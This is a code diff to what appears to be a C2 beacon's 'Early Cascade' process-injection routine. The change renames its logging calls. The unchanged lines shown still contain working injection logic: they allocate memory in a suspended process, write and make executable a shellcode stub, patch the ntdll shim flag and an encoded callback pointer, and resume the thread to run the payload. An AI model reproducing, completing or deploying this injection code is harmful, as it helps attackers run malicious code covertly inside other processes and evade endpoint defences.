@@ -223,15 +223,15 @@ BOOL inject_via_earlycascade(INJECTCONTEXT * context, LPVOID lpStartAddress, LPV
 	BOOL x64target = context->sameArch && context->targetArch == INJECT_ARCH_X64;
 
 	if (!context->isSuspended || context->hThread == NULL) {
-		spawn_log("ec: fork&run only (suspended + thread handle) - decline", 0x7fffffff);
+		KD("ec: fork&run only (suspended + thread handle) - decline", 0x7fffffff);
 		return FALSE;
 	}
 	if (!x64target) {
-		spawn_log("ec: x64->x64 only - decline", 0x7fffffff);
+		KD("ec: x64->x64 only - decline", 0x7fffffff);
 		return FALSE;
 	}
 	if (!ec_locate(&ec)) {
-		spawn_log("ec: anchors not found in local ntdll", 0x7fffffff);
+		KD("ec: anchors not found in local ntdll", 0x7fffffff);
 		return FALSE;
 	}
 
@@ -250,27 +250,27 @@ BOOL inject_via_earlycascade(INJECTCONTEXT * context, LPVOID lpStartAddress, LPV
 	remoteStub = (unsigned char *)beacon_VirtualAllocEx(context->hProcess, NULL, EC_STUB_SIZE,
 	                                                    MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
 	if (remoteStub == NULL) {
-		spawn_log("ec: VirtualAllocEx failed gle=", (long)GetLastError());
+		KD("ec: VirtualAllocEx failed gle=", (long)GetLastError());
 		return FALSE;
 	}
 
 	/* NtQueueApcThread in the TARGET = same VA as ours */
 	pNtQueueApcThread = (void *)GetProcAddress((HMODULE)targetNtdll, "NtQueueApcThread");
 	if (pNtQueueApcThread == NULL) {
-		spawn_log("ec: no NtQueueApcThread", 0x7fffffff);
+		KD("ec: no NtQueueApcThread", 0x7fffffff);
 		return FALSE;
 	}
 
 	ec_build_stub(stub, (unsigned char *)lpStartAddress, shimsT, pNtQueueApcThread, lpParameter);
 
 	if (!beacon_WriteProcessMemory(context->hProcess, remoteStub, stub, EC_STUB_SIZE, &got) || got != EC_STUB_SIZE) {
-		spawn_log("ec: stub write failed gle=", (long)GetLastError());
+		KD("ec: stub write failed gle=", (long)GetLastError());
 		return FALSE;
 	}
 	{
 		DWORD oldp = 0;
 		if (!beacon_VirtualProtectEx(context->hProcess, remoteStub, EC_STUB_SIZE, PAGE_EXECUTE_READ, &oldp)) {
-			spawn_log("ec: protect->RX failed gle=", (long)GetLastError());
+			KD("ec: protect->RX failed gle=", (long)GetLastError());
 			return FALSE;
 		}
 	}
@@ -279,7 +279,7 @@ BOOL inject_via_earlycascade(INJECTCONTEXT * context, LPVOID lpStartAddress, LPV
 	{
 		unsigned char one = 1;
 		if (!beacon_WriteProcessMemory(context->hProcess, shimsT, &one, 1, &got)) {
-			spawn_log("ec: shims write failed", 0x7fffffff);
+			KD("ec: shims write failed", 0x7fffffff);
 			return FALSE;
 		}
 	}
@@ -308,12 +308,12 @@ BOOL inject_via_earlycascade(INJECTCONTEXT * context, LPVOID lpStartAddress, LPV
 		}
 		encoded = encoded2;
 		if (!beacon_WriteProcessMemory(context->hProcess, pfnT, &encoded, 8, &got)) {
-			spawn_log("ec: pfn write failed", 0x7fffffff);
+			KD("ec: pfn write failed", 0x7fffffff);
 			return FALSE;
 		}
 	}
 
-	spawn_log("ec: armed stub=", (long)(long long)(size_t)remoteStub);
+	KD("ec: armed stub=", (long)(long long)(size_t)remoteStub);
 
 	/* fork&run contract (Outflank step 4): arm, then KICK the primary
 	 * thread - LdrInitializeThunk runs, the shim callback fires the stub,
@@ -321,13 +321,13 @@ BOOL inject_via_earlycascade(INJECTCONTEXT * context, LPVOID lpStartAddress, LPV
 	 * drains it. Without this resume the armed patsy just sits suspended
 	 * forever (v2 live: 'ec: armed' then nothing). */
 	if (context->hThread == NULL) {
-		spawn_log("ec: no primary thread handle - decline", 0x7fffffff);
+		KD("ec: no primary thread handle - decline", 0x7fffffff);
 		return FALSE;
 	}
 	if (gate_ResumeThread(context->hThread) == (DWORD)-1) {
-		spawn_log("ec: ResumeThread failed gle=", (long)GetLastError());
+		KD("ec: ResumeThread failed gle=", (long)GetLastError());
 		return FALSE;
 	}
-	spawn_log("ec: resumed primary thread", 0x7fffffff);
+	KD("ec: resumed primary thread", 0x7fffffff);
 	return TRUE;
 }
